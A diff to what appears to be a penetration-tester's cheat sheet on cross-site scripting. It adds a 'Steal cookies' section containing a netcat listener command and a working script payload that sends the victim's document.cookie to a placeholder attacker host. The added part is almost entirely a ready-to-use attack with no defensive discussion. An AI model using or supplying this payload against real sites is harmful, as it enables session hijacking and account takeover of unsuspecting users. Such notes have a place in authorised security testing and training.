@@ -8,3 +8,8 @@ To enter scripts into user inputs
 
 To listen to remote connection from browser redirection
 * In attacker machine, `nc -nlvp 80`
+
+## Steal cookies
+No need to have a bogus.php page
+* `nc -nlvp 80`
+* `<script>new Image().src="http://Attacker_ip/bogus.php?output="+document.cookie;</script>`
